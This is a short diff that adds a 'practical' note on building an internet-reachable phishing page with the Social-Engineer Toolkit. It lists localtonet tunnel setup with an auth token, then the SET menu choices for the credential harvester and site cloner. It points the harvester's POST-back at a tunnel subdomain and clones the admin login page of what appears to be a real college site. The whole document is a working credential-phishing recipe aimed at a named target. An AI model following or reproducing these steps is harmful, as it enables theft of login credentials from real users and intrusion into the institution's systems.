@@ -1,0 +1,20 @@
+Practical :
+Creating phishing page in wan level using setoolkit
+
+terminal 1:
+cd Downloads
+./localtonet authtoken [license key]
+
+
+terminal 2:
+sudo setoolkit
+1
+2
+3
+2
+IP address for the POST back in Harvester/Tabnabbing [192.168.0.178]:[localtonet subdomain]
+Enter the url to clone: http://ruce.ac.in/official/admin-login.php
+
+
+dxa3vjl.localto.net
+
